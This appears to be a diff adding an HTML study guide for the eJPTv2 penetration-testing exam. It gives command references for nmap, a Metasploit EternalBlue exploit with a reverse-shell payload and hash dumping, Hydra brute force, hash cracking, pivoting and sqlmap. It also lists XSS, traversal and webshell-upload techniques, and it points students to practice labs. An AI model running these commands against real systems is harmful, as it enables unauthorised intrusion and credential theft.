+        <div class="tool-use">Reverse shells, bind shells, port listening, file transfers, banner grabbing</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- COMMANDS -->
+<div class="section-full" id="commands">
+  <div class="section-inner">
+    <div class="section-label">04 — Commands</div>
+    <h2>Essential Command<br>Reference</h2>
+
+    <!-- TABS -->
+    <div class="tool-tabs">
+      <button class="tab-btn active" onclick="showTab('nmap')">Nmap</button>
+      <button class="tab-btn" onclick="showTab('msf')">Metasploit</button>
+      <button class="tab-btn" onclick="showTab('hydra')">Hydra</button>
+      <button class="tab-btn" onclick="showTab('pivot')">Pivoting</button>
+      <button class="tab-btn" onclick="showTab('linux')">Linux</button>
+    </div>
+
+    <!-- NMAP -->
+    <div class="tab-content active" id="tab-nmap">
+      <div class="code-block-header">nmap — network mapper</div>
+      <div class="code-block">
+<pre><span class="c-gray"># Host discovery — find live hosts on network</span>
+<span class="c-green">nmap</span> <span class="c-blue">-sn</span> 192.168.1.0/24
+
+<span class="c-gray"># SYN stealth scan on common ports</span>
+<span class="c-green">nmap</span> <span class="c-blue">-sS -p 1-1000</span> &lt;target&gt;
+
+<span class="c-gray"># Full port scan (all 65535 ports)</span>
+<span class="c-green">nmap</span> <span class="c-blue">-p-</span> &lt;target&gt;
+
+<span class="c-gray"># Service and version detection</span>
+<span class="c-green">nmap</span> <span class="c-blue">-sV</span> &lt;target&gt;
+
+<span class="c-gray"># OS fingerprinting</span>
+<span class="c-green">nmap</span> <span class="c-blue">-O</span> &lt;target&gt;
+
+<span class="c-gray"># Aggressive scan — OS + version + scripts + traceroute</span>
+<span class="c-green">nmap</span> <span class="c-blue">-A</span> &lt;target&gt;
+
+<span class="c-gray"># NSE script — check MS17-010 (EternalBlue)</span>
+<span class="c-green">nmap</span> <span class="c-blue">--script smb-vuln-ms17-010</span> &lt;target&gt;
+
+<span class="c-gray"># UDP scan (slow but important — DNS, SNMP)</span>
+<span class="c-green">nmap</span> <span class="c-blue">-sU -p 53,161,162</span> &lt;target&gt;
+
+<span class="c-gray"># Output to all formats (for reporting)</span>
+<span class="c-green">nmap</span> <span class="c-blue">-oA</span> output_file &lt;target&gt;
+
+<span class="c-gray"># Evade firewall — fragment packets</span>
+<span class="c-green">nmap</span> <span class="c-blue">-f</span> &lt;target&gt;</pre>
+      </div>
+    </div>
+
+    <!-- METASPLOIT -->
+    <div class="tab-content" id="tab-msf">
+      <div class="code-block-header">metasploit framework — msfconsole</div>
+      <div class="code-block">
+<pre><span class="c-gray"># Launch Metasploit</span>
+<span class="c-green">msfconsole</span>
+
+<span class="c-gray"># Search for a module</span>
+<span class="c-purple">search</span> eternalblue
+<span class="c-purple">search</span> type:exploit platform:windows smb
+
+<span class="c-gray"># Use a module</span>
+<span class="c-purple">use</span> exploit/windows/smb/ms17_010_eternalblue
+
+<span class="c-gray"># View required options</span>
+<span class="c-purple">show options</span>
+<span class="c-purple">show payloads</span>
+
+<span class="c-gray"># Configure and run</span>
+<span class="c-purple">set</span> RHOSTS 192.168.1.10
+<span class="c-purple">set</span> LHOST 192.168.1.5
+<span class="c-purple">set</span> payload windows/x64/meterpreter/reverse_tcp
+<span class="c-purple">run</span>
+
+<span class="c-gray"># --- Inside Meterpreter ---</span>
+<span class="c-blue">sysinfo</span>          <span class="c-gray"># system information</span>
+<span class="c-blue">getuid</span>           <span class="c-gray"># current user</span>
+<span class="c-blue">getsystem</span>        <span class="c-gray"># attempt privilege escalation</span>
+<span class="c-blue">hashdump</span>         <span class="c-gray"># dump NTLM password hashes</span>
+<span class="c-blue">shell</span>            <span class="c-gray"># drop to OS command shell</span>
+<span class="c-blue">upload</span> /file /path   <span class="c-gray"># upload file to target</span>
+<span class="c-blue">download</span> /file   <span class="c-gray"># download file from target</span>
+<span class="c-blue">ps</span>               <span class="c-gray"># list running processes</span>
+<span class="c-blue">migrate</span> &lt;PID&gt;    <span class="c-gray"># migrate to another process</span>
+<span class="c-blue">background</span>       <span class="c-gray"># background the session</span>
+<span class="c-blue">sessions -l</span>      <span class="c-gray"># list all sessions</span>
+<span class="c-blue">sessions -i 1</span>    <span class="c-gray"># interact with session 1</span></pre>
+      </div>
+    </div>
+
+    <!-- HYDRA -->
+    <div class="tab-content" id="tab-hydra">
+      <div class="code-block-header">hydra — brute force attacks</div>
+      <div class="code-block">
+<pre><span class="c-gray"># SSH brute force</span>
+<span class="c-green">hydra</span> <span class="c-blue">-l</span> admin <span class="c-blue">-P</span> /usr/share/wordlists/rockyou.txt <span class="c-orange">ssh</span>://192.168.1.10
+
+<span class="c-gray"># FTP brute force</span>
+<span class="c-green">hydra</span> <span class="c-blue">-l</span> admin <span class="c-blue">-P</span> rockyou.txt <span class="c-orange">ftp</span>://192.168.1.10
+
+<span class="c-gray"># HTTP POST form brute force</span>
+<span class="c-green">hydra</span> <span class="c-blue">-l</span> admin <span class="c-blue">-P</span> rockyou.txt 192.168.1.10 <span class="c-orange">http-post-form</span> \
+  "/login:user=^USER^&amp;pass=^PASS^:Invalid credentials"
+
+<span class="c-gray"># RDP brute force</span>
+<span class="c-green">hydra</span> <span class="c-blue">-l</span> administrator <span class="c-blue">-P</span> rockyou.txt <span class="c-orange">rdp</span>://192.168.1.10
+
+<span class="c-gray"># Username list + password list</span>
+<span class="c-green">hydra</span> <span class="c-blue">-L</span> users.txt <span class="c-blue">-P</span> rockyou.txt <span class="c-orange">ssh</span>://192.168.1.10
+
+<span class="c-gray"># John the Ripper — crack dumped hashes</span>
+<span class="c-green">john</span> <span class="c-blue">--wordlist</span>=/usr/share/wordlists/rockyou.txt hashes.txt
+
+<span class="c-gray"># Hashcat — NTLM hash (mode 1000)</span>
+<span class="c-green">hashcat</span> <span class="c-blue">-m 1000</span> hashes.txt /usr/share/wordlists/rockyou.txt
+
+<span class="c-gray"># Hashcat — MD5 (mode 0)</span>
+<span class="c-green">hashcat</span> <span class="c-blue">-m 0</span> hashes.txt rockyou.txt</pre>
+      </div>
+    </div>
+
+    <!-- PIVOTING -->
+    <div class="tab-content" id="tab-pivot">
+      <div class="code-block-header">post-exploitation — pivoting &amp; routing</div>
+      <div class="code-block">
+<pre><span class="c-gray"># Add route through compromised host (in Meterpreter)</span>
+<span class="c-blue">run autoroute</span> <span class="c-purple">-s</span> 10.10.10.0/24
+
+<span class="c-gray"># Port forward — local 8080 → internal host port 80</span>
+<span class="c-blue">portfwd add</span> <span class="c-purple">-l</span> 8080 <span class="c-purple">-p</span> 80 <span class="c-purple">-r</span> 10.10.10.5
+
+<span class="c-gray"># SOCKS proxy for proxychains</span>
+<span class="c-green">use</span> auxiliary/server/socks_proxy
+<span class="c-green">set</span> SRVPORT 9050
+<span class="c-green">set</span> VERSION 5
+<span class="c-green">run</span>
+
+<span class="c-gray"># Configure proxychains (/etc/proxychains.conf)</span>
+<span class="c-orange">socks5 127.0.0.1 9050</span>
+
+<span class="c-gray"># Scan internal network via proxychains</span>
+<span class="c-green">proxychains</span> nmap <span class="c-blue">-sT</span> 10.10.10.0/24
+
+<span class="c-gray"># Netcat reverse shell listener</span>
+<span class="c-green">nc</span> <span class="c-blue">-lvnp</span> 4444
+
+<span class="c-gray"># Gobuster directory enumeration</span>
+<span class="c-green">gobuster dir</span> <span class="c-blue">-u</span> http://target <span class="c-blue">-w</span> /usr/share/wordlists/dirb/common.txt
+
+<span class="c-gray"># SQLmap — automated SQL injection</span>
+<span class="c-green">sqlmap</span> <span class="c-blue">-u</span> "http://target/page?id=1" <span class="c-blue">--dbs</span></pre>
+      </div>
+    </div>
+
+    <!-- LINUX -->
+    <div class="tab-content" id="tab-linux">
+      <div class="code-block-header">linux — essential kali commands</div>
+      <div class="code-block">
+<pre><span class="c-gray"># Network interfaces</span>
+<span class="c-green">ip a</span>                          <span class="c-gray"># show all interfaces and IPs</span>
+<span class="c-green">ip route</span>                      <span class="c-gray"># show routing table</span>
+<span class="c-green">netstat -tulpn</span>                <span class="c-gray"># listening ports</span>
+
+<span class="c-gray"># User and privilege info</span>
+<span class="c-green">whoami</span>                        <span class="c-gray"># current user</span>
+<span class="c-green">id</span>                            <span class="c-gray"># UID, GID, groups</span>
+<span class="c-green">sudo -l</span>                       <span class="c-gray"># sudo privileges</span>
+<span class="c-green">cat /etc/passwd</span>               <span class="c-gray"># all user accounts</span>
+<span class="c-green">cat /etc/shadow</span>               <span class="c-gray"># hashes (root only)</span>
+
+<span class="c-gray"># File searching</span>
+<span class="c-green">find / -name "*.txt" 2>/dev/null</span>
+<span class="c-green">grep -r "password" /var/www/</span> <span class="c-gray"># search recursively</span>
+<span class="c-green">locate</span> filename
+
+<span class="c-gray"># SUID binary search (privesc)</span>
+<span class="c-green">find / -perm -u=s -type f 2>/dev/null</span>
+
+<span class="c-gray"># Process management</span>
+<span class="c-green">ps aux</span>                        <span class="c-gray"># all processes</span>
+<span class="c-green">kill -9</span> &lt;PID&gt;
+
+<span class="c-gray"># File operations</span>
+<span class="c-green">cat</span> file.txt
+<span class="c-green">grep</span> "keyword" file.txt
+<span class="c-green">cut -d":" -f1</span> /etc/passwd     <span class="c-gray"># extract usernames</span>
+<span class="c-green">sort | uniq</span>                   <span class="c-gray"># deduplicate output</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- WEB -->
+<div class="section-full" id="web">
+  <div class="section-inner">
+    <div class="section-label">05 — Web Application</div>
+    <h2>OWASP Top 10<br>for eJPTv2</h2>
+
+    <table class="vuln-table">
+      <thead>
+        <tr>
+          <th>Vulnerability</th>
+          <th>Severity</th>
+          <th>What to look for</th>
+          <th>Tool / Technique</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>SQL Injection</td>
+          <td><span class="badge badge-red">Critical</span></td>
+          <td>Login forms, search bars, URL parameters with IDs</td>
+          <td>sqlmap, manual <code>'</code> injection test</td>
+        </tr>
+        <tr>
+          <td>Cross-Site Scripting (XSS)</td>
+          <td><span class="badge badge-yellow">High</span></td>
+          <td>Reflected user input in page output, comment fields</td>
+          <td>Burp Suite, <code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+        </tr>
+        <tr>
+          <td>Directory Traversal</td>
+          <td><span class="badge badge-yellow">High</span></td>
+          <td>File path parameters like <code>?file=</code> or <code>?page=</code></td>
+          <td>Manual <code>../../../etc/passwd</code></td>
+        </tr>
+        <tr>
+          <td>Broken Authentication</td>
+          <td><span class="badge badge-red">Critical</span></td>
+          <td>Weak/default credentials, no lockout policy</td>
+          <td>Hydra, Burp Intruder, default cred lists</td>
+        </tr>
+        <tr>
+          <td>Sensitive Data Exposure</td>
+          <td><span class="badge badge-yellow">High</span></td>
+          <td>robots.txt, .git directories, backup files (.bak, .old)</td>
+          <td>Gobuster, manual URL guessing</td>
+        </tr>
+        <tr>
+          <td>Security Misconfiguration</td>
+          <td><span class="badge badge-blue">Medium</span></td>
+          <td>Default admin pages, debug endpoints, verbose errors</td>
+          <td>Nikto, manual browsing</td>
+        </tr>
+        <tr>
+          <td>File Upload Vulnerabilities</td>
+          <td><span class="badge badge-red">Critical</span></td>
+          <td>File upload forms without type validation</td>
+          <td>Upload .php webshell, Burp to bypass filters</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+</div>
+
+<!-- RESOURCES -->
+<div class="section-full" id="resources">
+  <div class="section-inner">
+    <div class="section-label">06 — Learning Resources</div>
+    <h2>Free Resources<br>to Prepare</h2>
+
+    <div class="resources-grid">
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">INE Starter Pass</div>
+          <span class="resource-cost cost-free">Free Tier</span>
+        </div>
+        <div class="resource-covers">Official eJPTv2 Penetration Testing Student (PTS) learning path — the primary study material aligned directly to the exam syllabus</div>
+      </div>
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">TryHackMe — Pre-Security</div>
+          <span class="resource-cost cost-free">Free</span>
+        </div>
+        <div class="resource-covers">Networking fundamentals, web fundamentals, and Linux basics — perfect first step before diving into exploitation</div>
+      </div>
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">TryHackMe — Jr Penetration Tester</div>
+          <span class="resource-cost cost-paid">Free/Paid</span>
+        </div>
+        <div class="resource-covers">Full eJPT-aligned learning path covering Metasploit, Burp Suite, privilege escalation, and network exploitation</div>
+      </div>
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">HackTheBox Starting Point</div>
+          <span class="resource-cost cost-free">Free</span>
+        </div>
+        <div class="resource-covers">Beginner-friendly guided machines with walkthroughs — excellent practical experience for the lab exam environment</div>
+      </div>
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">TCM — Practical Ethical Hacking</div>
+          <span class="resource-cost cost-paid">~$30</span>
+        </div>
+        <div class="resource-covers">Highly recommended paid course covering Metasploit, Active Directory basics, pivoting, and web app attacks in depth</div>
+      </div>
+      <div class="resource-card">
+        <div class="resource-header">
+          <div class="resource-name">YouTube — John Hammond</div>
+          <span class="resource-cost cost-free">Free</span>
+        </div>
+        <div class="resource-covers">CTF walkthroughs, Metasploit tutorials, and practical hacking videos — great supplementary learning</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ROADMAP -->
+<div class="section-full" id="roadmap">
+  <div class="section-inner">
+    <div class="section-label">07 — Study Plan</div>
+    <h2>Your 6-Week<br>Study Roadmap</h2>
+
+    <div class="roadmap">
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">01</div></div>
+        <div class="step-body">
+          <div class="step-title">Linux Fundamentals</div>
+          <div class="step-detail">TryHackMe "Linux Fundamentals" parts 1–3. Learn navigation, file permissions, process management, grep, and piping. Comfortable at the terminal is non-negotiable for the exam.</div>
+          <span class="step-duration">Week 1 — 1–2 hrs/day</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">02</div></div>
+        <div class="step-body">
+          <div class="step-title">Networking & TCP/IP</div>
+          <div class="step-detail">TryHackMe "Pre-Security" path — OSI model, IP addressing, subnetting, DNS, DHCP. Memorise common port numbers. Understand packet flow from browser request to server response.</div>
+          <span class="step-duration">Week 1–2 — 1–2 hrs/day</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">03</div></div>
+        <div class="step-body">
+          <div class="step-title">Nmap Mastery</div>
+          <div class="step-detail">Practice all scan types: SYN, UDP, version, OS, aggressive. Learn NSE scripts for SMB, HTTP, and vulnerability checks. Scan types and their use cases are directly tested on the exam.</div>
+          <span class="step-duration">Week 2 — daily practice</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">04</div></div>
+        <div class="step-body">
+          <div class="step-title">Metasploit & Exploitation</div>
+          <div class="step-detail">Work through the INE PTS path — Metasploit basics, module selection, payload types, Meterpreter commands. Practice on TryHackMe "Blue" and "Ice" rooms (EternalBlue).</div>
+          <span class="step-duration">Week 3 — 2 hrs/day</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">05</div></div>
+        <div class="step-body">
+          <div class="step-title">Web Application Testing</div>
+          <div class="step-detail">Burp Suite basics, OWASP Top 10 theory, SQLi detection, directory enumeration with Gobuster. TryHackMe "OWASP Top 10" room is perfect preparation for the web portion.</div>
+          <span class="step-duration">Week 4 — 1–2 hrs/day</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">06</div></div>
+        <div class="step-body">
+          <div class="step-title">Post-Exploitation & Pivoting</div>
+          <div class="step-detail">Meterpreter routing, autoroute, SOCKS proxy, proxychains. HackTheBox Starting Point machines that involve multi-host environments. Password cracking with Hydra and John.</div>
+          <span class="step-duration">Week 5 — 2 hrs/day</span>
+        </div>
+      </div>
+      <div class="roadmap-step">
+        <div class="step-indicator"><div class="step-num">07</div></div>
+        <div class="step-body">
+          <div class="step-title">Practice Labs & Exam Booking</div>
+          <div class="step-detail">Complete TryHackMe "Jr Penetration Tester" path. Do full mock runs. Buy exam voucher from ine.com. Read ALL 35 questions before touching anything on exam day.</div>
+          <span class="step-duration">Week 6 — exam ready</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- EXAM TIPS -->
+    <h2 style="margin-top:4rem">Exam Day<br>Strategy</h2>
+
+    <div class="tips-grid">
+      <div class="tip-card">
+        <div class="tip-num">01</div>
+        <div class="tip-title">Map the network first</div>
+        <div class="tip-desc">Always begin with a full host discovery sweep of the entire subnet. You cannot plan your attack without knowing what machines are live. Use nmap -sn on the /24 range provided.</div>
+      </div>
+      <div class="tip-card">
+        <div class="tip-num">02</div>
+        <div class="tip-title">Read all questions before exploiting</div>
+        <div class="tip-desc">All 35 questions guide exactly what you need to find. Many answers come from enumeration alone — no exploitation needed. Reading questions first saves hours of unnecessary work.</div>
+      </div>
+      <div class="tip-card">
+        <div class="tip-num">03</div>
+        <div class="tip-title">Take detailed notes constantly</div>
+        <div class="tip-desc">Log every IP, open port, credential found, and flag collected in a text file or CherryTree. The 48-hour window is long — you will forget things without notes.</div>
+      </div>
+      <div class="tip-card">
+        <div class="tip-num">04</div>
+        <div class="tip-title">Move on when stuck</div>
+        <div class="tip-desc">If an exploit or approach isn't working after 20 minutes, switch to a different machine or attack vector. Return fresh later. You have 48 hours — use them across the whole environment.</div>
+      </div>
+    </div>
+
+    <!-- CERT PATH -->
+    <h2 style="margin-top:4rem">Certification<br>Progression Path</h2>
+
+    <div class="cert-path">
+      <div class="cert-step current">
+        <div class="cert-badge">eJPTv2</div>
+        <div class="cert-name">You are here — Junior Pentester</div>
+      </div>
+      <div class="cert-step">
+        <div class="cert-badge">eWPT</div>
+        <div class="cert-name">Web Application Pentester</div>
+      </div>
+      <div class="cert-step">
+        <div class="cert-badge">eCPPT</div>
+        <div class="cert-name">Certified Professional Pentester</div>
+      </div>
+      <div class="cert-step">
+        <div class="cert-badge">OSCP</div>
+        <div class="cert-name">OffSec Certified Professional</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<footer>
+  <p class="footer-text">eJPTv2 Complete Study Guide · Built for aspiring penetration testers · Exam by <span>INE / eLearnSecurity</span></p>
+</footer>
+
+<script>
+function showTab(name) {
+  document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+  document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+  document.getElementById('tab-' + name).classList.add('active');
+  event.target.classList.add('active');
+}
+</script>
+</body>
+</html>
